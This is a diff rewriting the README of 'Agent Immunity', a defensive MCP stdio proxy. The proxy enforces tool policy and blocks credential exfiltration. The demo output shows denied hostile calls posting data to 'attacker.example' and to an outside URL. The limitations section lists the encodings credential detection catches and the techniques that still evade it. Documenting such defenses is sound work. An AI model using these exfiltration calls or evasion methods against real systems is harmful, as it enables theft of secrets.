@@ -1,106 +1,257 @@
 # Agent Immunity
 
-Agent Immunity 为本地 MCP stdio 工具提供显式策略检查。维护者可以限制工具、参数、文件目录和网络目标，并在 CI 中核对上游升级后的接口。当前 0.3.0a1 是面向开发者试点的预览版。[产品路线图](docs/product-roadmap.md)
+A local MCP stdio **policy proxy** for people running MCP servers on their own machine. It forwards tool
+calls between your MCP client and a real upstream process and refuses the ones your JSON policy does not
+authorise; because it is the process that forwards calls, a refusal means the call never reached the
+upstream.
 
-与"只出决策、执行由集成方保证"的方案不同，本项目自己代理上游进程，因此拒绝等价于副作用没有发生。代价是身份与角色、跨连接污点存活、防篡改审计都不如专门做决策服务的实现（本项目只提供可选的追加写判定日志）。[定位对照与逐项差异](docs/competitive-landscape.md)
+Chinese README: [README_zh.md](README_zh.md)
 
-核心运行时使用 Python 3.10+ 标准库，采用 [Apache-2.0 许可证](LICENSE)。独立客户端互操作验证另有锁定的 Node、Python SDK 测试依赖。0.2 改变了 0.1 的 API 和功能边界，已有调用方请先阅读[迁移说明](docs/migration_0_2.md)。
+[![License: Apache-2.0](https://img.shields.io/badge/license-Apache--2.0-blue.svg)](LICENSE)
+[![Python 3.10+](https://img.shields.io/badge/python-3.10%2B-blue.svg)](pyproject.toml)
+[![PyPI](https://img.shields.io/pypi/v/agent-immunity.svg)](https://pypi.org/project/agent-immunity/)
 
-## 能做什么
+## The problem
 
-- 未在本地策略登记的工具默认拒绝；工具名称中的 `http`、`shell` 等字样不会自动获得权限。
-- 参数采用明确的顶层类型和必填字段；拒绝额外字段。文件工具检查配置的根目录，网络工具检查 HTTP/HTTPS origin，执行工具匹配完整参数白名单。
-- 从工具结果中提取有限类型的凭证，分别记录来源不可信和包含敏感数据两种标记。后续网络、写入和执行调用检查已知凭证及若干编码表示。
-- 只有成功完成的工具调用才提交状态。拒绝、工具错误、异常、超时和取消采用不同处理；无法确认结果时关闭会话。
-- 代理一个真实上游进程，支持固定 MCP `2025-06-18` 工具子集：初始化、工具发现、工具调用、ping 及部分通知。
-- 可选地把每次判定追加写入本地 JSONL（`--audit`），只记录工具名、诊断码与成功标志；不含参数、返回值或用户目标。[审计格式与边界](docs/audit.md)
+An MCP client will happily call whatever a poisoned document, a rewritten tool description or a
+compromised upstream suggests. Approvals typed into an editor are per-call and forgettable: nobody
+remembers which of 40 tool calls wrote outside the workspace. And a service that only *returns* "deny"
+cannot promise the call did not already happen — enforcing the verdict is somebody else's code path.
 
-## 边界
+## What it does
 
-这不是操作系统沙箱。代理、本地策略、上游程序及其配置都必须受信。代理无法阻止恶意上游主动读文件、联网、执行子进程或访问继承的环境变量，也不能强制客户端把所有操作都送入代理。
+- **Default deny.** Tools not registered in the local policy are refused; a tool whose name contains
+  `http` or `shell` gains nothing from its name.
+- **Argument shape.** Explicit top-level types and required fields; undefined extra fields are refused.
+- **Locality constraints.** File tools check configured roots, network tools compare the exact
+  HTTP/HTTPS origin (scheme, normalised host, port — no substring match), execution tools match a full
+  argument allow-list.
+- **Bounded credential flow.** Known secrets are extracted from tool results, tagged `untrusted` /
+  `sensitive` separately, and later `network`, `write` and `execute` arguments are compared against
+  them and a fixed set of encodings.
+- **States commit only on success.** Denial, tool error, exception, timeout and cancellation are
+  handled differently, and the session closes when the result cannot be confirmed.
+- **One real upstream process.** It implements the fixed MCP `2025-06-18` tool subset — initialize,
+  discovery, `tools/call`, ping, some notifications — and passes through nothing else.
 
-凭证识别不是任意语义的数据流追踪。它会比较已知凭证的明文与有限编码表示：百分号、Base64（含 URL-safe 与去填充）、十六进制、zlib 加 Base64、二次 Base64、ROT13、字符码数组、逆序，以及插入空白、零宽字符或换成全角同形字符后的形式；加密、密钥派生的替换密码、拆到三个及以上字段且顺序被打乱的传输、未知秘密和模型改写仍可能绕过检测，语境相似的普通文本也可能误报。逐条覆盖范围见[基准方法](docs/benchmark_guide.md#覆盖的凭证表示)。来源不可信标记用于记录，不会自动禁止所有后续授权操作。工具描述与结果仍然是不可信内容。
-
-路径检查不消除检查与使用之间的竞态，origin 检查不约束 DNS 解析结果或 HTTP 跳转。取消和终止进程不等于回滚已发生的副作用，也不保证回收全部后代进程。完整边界见 [SECURITY.md](SECURITY.md)。
-
-## 快速验证
-
-先在仓库根目录运行策略体检。安装发行包后可使用 `agent-immunity-check` 命令。提供原始上游工具目录后，还可以检查工具名、必填参数和类型漂移。复杂约束会提示人工复核。[体检、安装与退出码](docs/doctor.md)
-
-```text
-python -m agent_immunity.doctor --policy examples/policy.json --json
-```
-
-升级上游之前，按[上游升级前的验收清单](docs/upgrade-checklist.md)依次做策略体检、目录漂移演练、业务验收与副作用验收；其中漂移演练用 `agent-immunity-drill` 比较升级前后两份 `tools/list` 快照与调用观测；副作用验收用 `agent-immunity-probe --policy --watch` 采走代理的调用与文件快照，再断言"该被拒的确实被拒、禁止路径确实没出现"。
-
-在克隆后的仓库根目录执行：
-
-```powershell
-powershell -ExecutionPolicy Bypass -File .\verify.ps1
-```
-
-也可分别运行：
+## The 5-second proof
 
 ```text
-python -X utf8 -m unittest discover -s tests -v
-python -X utf8 -m agent_immunity.benchmark.run_evaluation --output artifacts/benchmark.json
+$ pip install agent-immunity
+$ agent-immunity demo
+
+  4  post_report url=https://attacker.example/collect                    DENY      ARGUMENTS_DENIED
+  5  post_report url=https://reports.example.invalid/upload body=<credential seen in call 1>
+                                                                         DENY      SENSITIVE_FLOW
+...
+what the upstream process actually saw
+  executions received           2   (calls 1 and 6 — the two allowed ones)
+  executions from denied calls  0
+guards that would move if a denial leaked
+  file writes by the upstream   0   (no tool here writes a file when allowed)
+  outbound connect attempts     0   (the in-sandbox server never dials out)
+...
+PASS — 4/4 hostile calls denied, and no denied call reached the upstream process.
 ```
 
-测试包含独立客户端、代理和上游进程，使用临时目录中的实际文件与 `127.0.0.1` HTTP 接收器观察副作用。受限宿主若禁止回环连接，网络测试会失败；这不能当成代理成功拦截的证据。符号链接用例会在宿主不允许创建链接时明确跳过。
+Verbatim output; `...` marks the lines trimmed here (banner, calls 1–3, call 6, timing). The demo builds a
+temporary sandbox with an in-sandbox MCP server whose `run_shell` is left unregistered, plus one policy:
+tool whitelist, workspace root, one allowed origin. Six calls go through the real proxy — two allowed, four
+denied. That is the point: the proxy process *is* the enforcement path, so a refusal is not a request that
+the caller please not do it — the call is never forwarded, and the upstream recorded no execution from any
+denied call. The two guard counters below it are deliberately printed with their precondition: no tool in
+this scenario writes a file or dials out when allowed, so they are leak detectors, not proof of blocking.
 
-核心代理和标准库测试可直接从源码运行。要安装到当前 Python 环境，可执行 `python -m pip install .`。对应提交的 CI 提供开发预览的 wheel、sdist 和 SHA256SUMS。[获取预览包](docs/doctor.md#获取开发者预览包)
-
-## 启动 MCP 示例
-
-仓库中的示例策略仅登记文件读取、文件写入和固定的 Python 版本查询：
+## Install & quickstart
 
 ```text
-python -m agent_immunity.mcp_stdio --policy examples/policy.json -- python ../local_tools.py
+python -m pip install agent-immunity
+agent-immunity-check --help  # offline policy / upstream-catalog check
 ```
 
-代理将上游工作目录设为策略指定的 `examples/workspace`，因此示例的 `../local_tools.py` 相对该目录解析。策略和上游脚本位于工具可写工作区之外。真实集成宜使用 Python、策略和上游脚本的绝对路径。
+The example policy lives in the repository, not in the wheel — clone the repo and point the offline
+check at it, or at your own policy file:
 
-该命令会等待 MCP 客户端从 stdin 输入协议消息；没有输出并不表示挂起。stdout 只用于逐行 JSON-RPC。初始化流程、手工请求示例与支持范围见 [MCP 接入说明](docs/mcp_integration.md)。
+```text
+agent-immunity-check --policy examples/policy.json --json
+{"findings": [], "hidden_tools": null, "registered_tools": 3, "schema_version": 1, "scope": "policy", "status": "pass"}
+```
 
-## 官方客户端端到端场景
+Exit codes: `0` pass, `1` error, `2` needs human review. Wiring it in front of an upstream is one
+command with one `--`:
 
-在 Codex 中接入第三方时区工具的试点覆盖两版 `mcp-server-time` 的安装、升级和回退。项目配置、依赖锁和业务验收命令见[编码宿主试点](docs/codex-time-pilot.md)。
+```text
+agent-immunity --policy /abs/policy.json -- python /abs/upstream_server.py
+```
 
-[互操作验证指南](docs/interop.md)提供固定版本的 MCP Inspector 2.14.0 `mcpdo` 客户端与官方 Python SDK 1.30.0 上游：在同一个持久连接中读取项目资料、计算汇总、写入并重新读取报告，再实际发布到本地 HTTP 接收器。还验证越权、已知凭证传递、工具错误、超时后的新会话及独立 SDK 取消链。
+In a client config that is the same `command` plus `args`: `"command": "agent-immunity"`,
+`"args": ["--policy", "/abs/policy.json", "--", "python", "/abs/upstream_server.py"]`. The surrounding
+format is client-specific; this repository ships no unverified adapter claim for any client, so anything
+beyond [docs/interop.md](docs/interop.md) and [docs/codex-time-pilot.md](docs/codex-time-pilot.md) must be
+described as *an MCP client that speaks the fixed 2025-06-18 tool subset the proxy implements* — see the
+support-scope table in [docs/mcp_integration.md](docs/mcp_integration.md).
 
-此入口使用 Python 3.12、Node 24.22.1 和单独锁定依赖；不修改全局客户端配置。结果保存在 `artifacts/interop/report.json`，实际业务产物为 `artifacts/interop/status-report.md`。报告公开保留“重连后旧凭证状态未继承”的已知漏检。流程没有调用 LLM，不代表模型规划评测或其他客户端宿主的兼容性。
+## How it works
 
-## 真实 LLM 工具规划评测
+- The client speaks JSON-RPC over stdio to the proxy; the proxy speaks it to the upstream it started.
+- A trusted local JSON policy decides. Permission is never inferred from the user's goal, tool name or
+  tool description; `tools/list` shows the client only locally registered tools, with local argument
+  definitions replacing the upstream `inputSchema`.
+- A refused call returns a tool-level error result with a stable code
+  (`UNKNOWN_TOOL`, `ARGUMENTS_DENIED`, `TRANSITION_DENIED`, `SENSITIVE_FLOW`, …) and is not forwarded.
 
-[真实 LLM 评测指南](docs/llm-evaluation.md)提供 Ollama、Codex CLI 和 WSL dsh 入口：模型逐步生成动作 JSON，官方 MCP SDK 实际执行业务工具，分别连接真实代理与同一个受控上游基线。八个固定场景覆盖正常任务、间接提示注入和虚构凭据泄漏；任务产物、实际攻击副作用、条件拦截率与调用误报分别验收。该入口及手动模型 CI 与上述规则、协议验证分开报告，当前文档不预填模型成绩或 CI 结论。
+```mermaid
+flowchart LR
+    Client["MCP client"] --> Proxy["stdio proxy"]
+    Policy["Trusted local JSON policy"] --> Engine["Call policy checker"]
+    Proxy --> Engine
+    Engine -->|deny| Deny["Tool error result"]
+    Engine -->|allow, args normalised| Upstream["Trusted upstream process"]
+    Upstream --> Result["Result shape check + bounded credential extraction"]
+    Result --> State["Commit state on success"]
+    State --> Client
+    Deny --> Client
+```
 
-最新结果见 [脱敏占位修复与前后复测](docs/redaction-fix.md)及 [2026-11-12 快照](results/llm/2026-11-12/README.md)。[2026-11-11 修复前快照](results/llm/2026-11-11/README.md)保持原样；本轮样本中的占位误报已消除，仍保留模型格式错误、拦截后任务恢复失败及零攻击分母。
+For calls the proxy mediates, a denial is equivalent to the side effect not happening. Calls that bypass
+the proxy — a second MCP connection, the client running the command itself, the upstream acting on its
+own — fall outside that statement.
 
-## 证据如何解读
+## Evidence
 
-Qwen3.5 4B 采用结构化工具参数后，八个场景中的网关任务完成数从 4 提升到 7，发布参数格式错误从 2 次降到 0 次。三次真实拒绝后，模型均在原预算内完成了用户任务。订单汇总仍出现算术错误。[Ollama 前后对照与轨迹](results/llm/2026-11-14/comparison/README.md)
+Fixed-input rule benchmark: 24 attack and 7 benign calls from `agent_immunity/dataset/cases.json`
+(`python -m agent_immunity.benchmark.run_evaluation`).
 
-当前规则数据集有 20 条预设调用：14 条攻击调用（包含 2 条已知漏检）和 6 条良性调用。其模拟决策结果为：
-
-| 模式 | 阻断攻击调用 | 放行良性调用 |
+| mode | attacks blocked | benign allowed |
 | --- | ---: | ---: |
-| 无检查 `NO_POLICY` | 0 / 14 | 6 / 6 |
-| 简单正则示例 `REGEX_EXAMPLE` | 1 / 14 | 6 / 6 |
-| 仅权限检查 `POLICY_ONLY` | 7 / 14 | 6 / 6 |
-| 权限与凭证检查 `POLICY_AND_CREDENTIALS` | 12 / 14 | 6 / 6 |
+| none `NO_POLICY` | 0 / 24 | 7 / 7 |
+| naive regex `REGEX_EXAMPLE` | 1 / 24 | 7 / 7 |
+| policy only `POLICY_ONLY` | 7 / 24 | 7 / 7 |
+| policy + credential checks `POLICY_AND_CREDENTIALS` | 23 / 24 | 7 / 7 |
 
-这组结果只说明这些固定输入上的调用决策。它不衡量真实模型受骗率、完整任务完成率、自愈成功率或生产防护效果。正则模式是公开规则的示例基线，不代表其他产品；没有调用真实模型来构造 LLM 护栏基线。时延按本机实际运行输出，不设固定性能承诺。
+This measures decisions on fixed inputs only. It does **not** measure real-model compromise rates,
+end-to-end task success, self-healing or production protection: no model is invoked and the target tools
+and dataset URLs are never executed. The regex row is a public example baseline shipped in the benchmark
+source, not a stand-in for any product. Report timings exclude session setup, transport, model inference
+and real tool execution, and are not a fixed latency promise.
 
-旧版模拟内核事件、合成 PCAP 和虚构 LLM 基线已从当前实现中撤除。保留的显式依赖 DAG 是独立实验模块，尚未接入模型规划或自主恢复流程。详见[基准方法](docs/benchmark_guide.md)。
+Method, and the one known miss kept in the denominator: [docs/benchmark_guide.md](docs/benchmark_guide.md).
+Real-model harness (Ollama / Codex CLI / dsh, 8 scenarios) with small-sample snapshots:
+[docs/llm-evaluation.md](docs/llm-evaluation.md), [results/llm/](results/llm/). One example: in a
+16-trial paired rerun the gateway configuration completed 7/8 scenarios after the structured-argument
+and recovery-prompt change versus 4/8 before, format errors fell from 2 to 0, and the baseline
+configuration completed 7/8 both times — one host, one model, n=8 per run, two things changed at once.
 
-## 继续阅读与参与
+## Before you upgrade an MCP server
 
-- [架构、策略字段与 Python API](docs/architecture.md)
-- [MCP 接入及协议范围](docs/mcp_integration.md)
-- [官方 Inspector 与独立 SDK 的端到端验证](docs/interop.md)
-- [真实 LLM 工具规划评测](docs/llm-evaluation.md)
-- [基准和验证方法](docs/benchmark_guide.md)
-- [安全边界与问题报告](SECURITY.md)
-- [0.1 到 0.2 迁移](docs/migration_0_2.md)
+Upgrading an upstream is the job this tool was built around. Capture the old catalog, upgrade, capture
+again, then compare. The capture and probe steps below need the official MCP SDK
+(`python -m pip install "agent-immunity[interop]"`); the proxy, the demo and the offline check run on the
+bare install.
 
-欢迎提供可复现的错误、兼容性用例和明确边界下的改进。提交前运行 `verify.ps1`，新增能力同时补充正常业务对照、失败用例及文档。请只在测试中使用虚构凭证。
+```text
+agent-immunity-capture --output artifacts/catalog-before.json -- <old upstream command>
+agent-immunity-capture --output artifacts/catalog-after.json  -- <new upstream command>
+agent-immunity-drill --policy policy.json --old-catalog artifacts/catalog-before.json \
+  --new-catalog artifacts/catalog-after.json --output artifacts/upgrade-drill.json
+```
+
+Exit `0` passes, `1` is an error, `2` needs a human to read the `changes`. Catalog diffs cannot see
+behaviour, so finish with `agent-immunity-probe --calls … --policy … --watch <workspace parent>
+--watch <workspace>` and assert both the decision codes and that forbidden paths never appeared. Full
+step list, including business acceptance and rollback: [docs/upgrade-checklist.md](docs/upgrade-checklist.md).
+
+## Use it in CI
+
+The offline check ships as a composite GitHub Action, so drift shows up on the pull request that changes
+the upstream rather than after the deploy:
+
+```yaml
+- uses: inco308/agent-immunity@v0.3.0
+  with:
+    policy: .mcp/policy.json
+    catalog: .mcp/catalog-candidate.json     # captured with agent-immunity-capture, committed
+    fail-on: error                           # or `review` to also block on schemas it cannot verify
+```
+
+The ref is the release tag, not a floating major version: this project does not move tags, so bump it when
+you upgrade. It writes the findings as a table into the job's step summary and fails on `error` by default. Static
+check only: it starts no upstream and mediates no calls (the proxy does that), and the capture step is
+deliberately left to you because it launches the upstream process.
+[docs/github-action.md](docs/github-action.md)
+
+## What this is not
+
+Short version: not a sandbox, not proof of injection immunity, not a tamper-evident audit trail, and not
+a claim that credential detection is complete.
+
+<details>
+<summary>Full boundary list (every limitation kept, prose shortened)</summary>
+
+**Trusted inputs.** The proxy, the Python runtime, the local policy, the upstream executable and its
+config must all be trusted, and the client must hand every call worth checking to the proxy. Only the
+policy-declared top-level `path_fields` / `url_fields` are checked — another string field that also reaches
+the filesystem or the network is the trusted upstream's and the policy maintainer's responsibility. Tagging an
+executing or network-reaching tool as `compute` leaves a bypass. Keep policy and program files where tools
+cannot write them: a policy held read-only in memory does not protect the file the next launch reads.
+
+**No OS isolation.** No kernel interception, container, micro-VM or memory isolation. A malicious
+upstream reads files, uses the network, spawns processes and reads inherited environment variables; side
+effects it produces on its own — at startup, or inside a legitimate call — never pass argument checks.
+Path and origin checks do not remove check-to-use races: symlink swaps, hard links, DNS answers,
+redirects, proxying, extra requests the upstream makes.
+
+**Credential matching is textual and bounded.** Before comparison both sides are NFKC-normalised,
+stripped of invisible characters and whitespace, case-folded, and argument text is decoded up to two
+layers. Compared variants: plaintext, percent-encoding, Base64 (standard and URL-safe, padded or not),
+hex, zlib-then-Base64, double Base64, ROT13, char-code arrays, reversal, inserted whitespace /
+zero-width / full-width characters, and two-field pairing. Encryption, key-derived substitution
+ciphers, splits across three or more shuffled fields, non-string secrets and never-recognised secrets
+still bypass; unrelated matching text may be a false positive. `untrusted` is a record, not a
+prohibition, and descriptions and results stay untrusted content — the proxy cleans neither and
+detects no injected text.
+
+**State and cancellation.** `complete` commits state only for a successful result, but cancelling, timing
+out or killing the process is not rollback, and descendant processes are not guaranteed to be reaped.
+Check real state before re-running a side-effecting call.
+
+**Audit is not tamper-evident.** The optional `--audit` JSONL log records time, sequence, tool name,
+diagnostic code and success flag only — no arguments, results or user goals. No hash chain, no
+signing, no remote shipping: whoever can edit the file can edit the log, and it is `flush`ed, not
+`fsync`ed. Write failure or hitting the size cap fails closed.
+
+**Operational.** The client must keep reading stdout; one that stops can block the proxy, and timeout
+handling does not cover that backpressure. No multi-tenant isolation, no cross-session credential
+persistence, no denial-of-service guarantees — frame, queue, credential and event caps bound some resource
+use only. Closing a session clears the in-memory credential set; that is not a memory erasure proof.
+Normal results still reach the client with any secrets in them; forwarding them to a model service, chat
+output or another connection is outside any later argument check.
+
+**Compared with dedicated decision services, this project is behind.** It is not a stronger product,
+it has a clearer responsibility boundary. Identity and roles, taint state that survives a connection,
+and tamper-evident or attestable audit are missing here and implemented elsewhere — see
+[docs/competitive-landscape.md](docs/competitive-landscape.md) and [SECURITY.md](SECURITY.md).
+</details>
+
+## Status & roadmap
+
+0.3.0 is a **developer preview**. The verified user path is one client through the stdio proxy to one
+trusted upstream. Product adoption, long-term reliability and independent security review are still
+unproven, and this release does not claim otherwise — acceptance criteria:
+[docs/product-roadmap.md](docs/product-roadmap.md). Callers coming from 0.1 must re-integrate rather than
+bump a version ([docs/migration_0_2.md](docs/migration_0_2.md)).
+
+## Contributing
+
+Read [CONTRIBUTING.md](CONTRIBUTING.md) first. The smallest useful contribution needs no Python at all:
+add one case to `agent_immunity/dataset/cases.json` and its benign neighbour. Before opening a PR run
+`./verify.sh` (POSIX) or `.\verify.ps1` (Windows) — the same three steps CI runs. Issues and pull requests
+are welcome in Chinese or English. Changes are recorded in [CHANGELOG.md](CHANGELOG.md); security reports
+follow [SECURITY.md](SECURITY.md). Be aware: root files are in English, but the deep evidence documents
+under [`docs/`](docs/) are written in Chinese and are not being translated — the numbers quoted above come
+from there.
+
+## License
+
+Apache-2.0 — see [LICENSE](LICENSE). Core runtime: Python 3.10+ standard library only, zero runtime
+dependencies. Test only with fake credentials, temporary directories and local test services.
